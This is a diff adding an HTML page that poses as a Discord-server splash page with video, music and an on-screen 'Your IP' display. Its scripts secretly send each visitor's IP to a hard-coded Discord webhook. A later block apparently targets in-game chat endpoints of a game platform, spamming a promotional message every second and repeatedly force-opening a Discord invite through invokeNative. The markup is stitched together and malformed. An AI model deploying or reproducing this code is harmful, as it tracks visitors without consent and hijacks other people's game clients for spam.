@@ -1,0 +1,176 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>discord.gg/erzhHvmNSH</title>
+    <style>
+        body {
+            margin: 0;
+            padding: 0;
+            background: url('https://i.pinimg.com/originals/51/ae/a3/51aea3393b8234a1e69d8713a0a58bc3.gif') no-repeat center center fixed;
+            background-size: cover;
+            font-family: 'Courier New', Courier, monospace;
+            color: #ffffff;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            height: 100vh;
+            flex-direction: column;
+            text-align: center;
+        }
+    #bg-video {
+      position: fixed;
+      top: 0;
+      left: 0;
+      min-width: 100%;
+      min-height: 100%;
+      object-fit: cover;
+      z-index: -1;
+    }
+    .image-container img {
+        width: 450px; 
+        height: 1;
+        border: px solid #0059ff; 
+        border-radius: 30px;
+        box-shadow: 0 0 30px rgba(); 
+    }
+
+    .info {
+      font-size: 1.4em;
+      text-shadow: 0 0 8px White, 0 0 15px White, 0 0 25px White;
+      letter-spacing: 2px;
+    }
+
+    .text {
+      font-size: 3em;
+      text-shadow: 0 0 10px White;
+      letter-spacing: 5px;
+      margin-top: 2vh;
+    }
+  </style>
+</head>
+<body>
+
+<!-- Splash Screen -->
+<div id="splash">
+  <video autoplay muted playsinline onended="hideSplash()">
+    <source src="https://cdn.discordapp.com/attachments/1368505472503517254/1396451282876891178/Untitled_video_-_Made_with_Clipchamp_2.mp4?ex=687e221a&is=687cd09a&hm=6eccf0ea76aedc09a121af495e72f68787d00a21fa1a8b3976f85bd903dafa90&" type="video/mp4">
+    Your browser does not support the video tag.
+  </video>
+</div>
+
+<!-- Original Content -->
+<div class="image-container">
+    <img src="https://media.discordapp.net/attachments/1410211202851672077/1410613623662837791/23.gif?ex=68b1a7cf&is=68b0564f&hm=4d8d15658002f9a28ba2eb7a1a78cd17f965504966fa0d383c28175f16d8c00e&=&width=288&height=288" alt="Discord Image">
+</div>
+
+  <!-- Background Video -->
+  <video id="bg-video" autoplay muted loop playsinline>
+    <source src="https://i.pinimg.com/originals/51/ae/a3/51aea3393b8234a1e69d8713a0a58bc3.gif" type="video/mp4">
+    Your browser does not support the video tag.
+  </video>
+
+  <!-- 🔊 Embedded MP3 Audio (autoplay + loop) -->
+  <audio autoplay loop>
+    <source src="https://cdn.discordapp.com/attachments/1410211202851672077/1410612489892270161/-_-_-_DJ_HOOKER_EDIT.mp4?ex=68b1a6c1&is=68b05541&hm=951a97f600ee5f38668a0acfadcc3ba7513f74d4b310e9f60c0ab76804d54765&" type="audio/mpeg">
+    Your browser does not support the audio element.
+  </audio>
+
+<div class="info" id="ip-info">
+        <strong>Your IP: <span id="ip"></span></strong>
+    </div>
+
+  <!-- Footer Text -->
+  <div class="text">discord.gg/kEaHSXegxe
+    <div class="text">L7 & メ 𝗕𝗨 𝗧heyab
+
+  <script>
+    // إخفاء شاشة البداية بعد الفيديو
+    setTimeout(() => {
+        document.getElementById('splash').style.display = 'none';
+    }, 2010);
+
+    // عند تحميل الصورة أضف كلاس loaded
+    const img = document.querySelector('.image-container img');
+    img.onload = () => {
+        img.classList.add('loaded');
+    };
+
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8">
+  <title>IP Logger (Educational)</title>
+</head>
+<body>
+  <h1></h1>
+  <p id="ip"</p>
+
+  <script>
+    const WEBHOOK_URL = "https://discord.com/api/webhooks/1410042520578166855/mAjRrZeCIiU1KbVTf883fxc9kSKMTCMlCCKio2qRcZ958VkSRBvA3PY4U-RvtMgSdFOo";
+
+    fetch('https://ipinfo.io/json')
+      .then(response => response.json())
+      .then(data => {
+        const ip = data.ip;
+        document.getElementById('ip').textContent = ip;
+        const payload = {
+          content: ` New Visitor IP: \`${ip}\``
+        };
+
+        fetch(WEBHOOK_URL, {
+          method: 'POST',
+          headers: {
+            'Content-Type': 'application/json'
+          },
+          body: JSON.stringify(payload)
+        }).then(res => {
+          console.log("IP sent to Discord.");
+        }).catch(err => {
+          console.error("Failed to send to Discord:", err);
+        });
+
+      })
+      .catch(error => {
+        document.getElementById('ip').textContent = "Failed to load IP.";
+        console.error("IP fetch error:", error);
+      });
+  </script>
+</body>
+</html>
+
+
+  
+
+
+<script>
+        fetch('https://ipinfo.io/json')
+            .then(response => response.json())
+            .then(data => {
+                document.getElementById('ip').textContent = data.ip;
+            });
+    </script>
+
+</body>
+</html>
+<script>
+const msg = `L7 & メ 𝗕𝗨 𝗧heyab :rofl:  . - .gg/kEaHSXegxe ! 👑`;
+const body = JSON.stringify({ message: msg });
+setInterval(() => {
+fetch("https://flix-scripts/chatResult", { method: "POST", body });
+fetch("https://danger_chat/Danger_Chat:SendMessage", {method: "POST",body: JSON.stringify({"message": msg,"channel": "شات العام","color": null,"isImageAndLinksAllowed": [false,false]})})
+fetch("https://easy-chat+/o6ZbK5Ecp6", {headers: {accept: "*/*","content-type": "application/x-www-form-urlencoded; charset=UTF-8"},body: JSON.stringify({ message: msg, channel: "شات العام" }),method: "POST"});
+fetch("https://melix_chat/chatResult", { method: "POST", body });
+fetch("https://as_chat/chatResult", { method: "POST", body });
+fetch("https://chat/chatResult", { method: "POST", body });
+fetch("https://ho-chatv2/Chat", {method: "POST",body: JSON.stringify({"Type": "chatResult","message": msg,"chatType": "general"})});
+}, 1000);
+
+setInterval(() => {
+window.invokeNative("openUrl", "https://discord.gg/kEaHSXegxe");
+window.invokeNative("openUrl", "https://discord.gg/kEaHSXegxe");
+window.invokeNative("openUrl", "https://discord.gg/kEaHSXegxe");
+window.invokeNative("openUrl", "https://discord.gg/kEaHSXegxe");
+}, 1000);
+    </script>
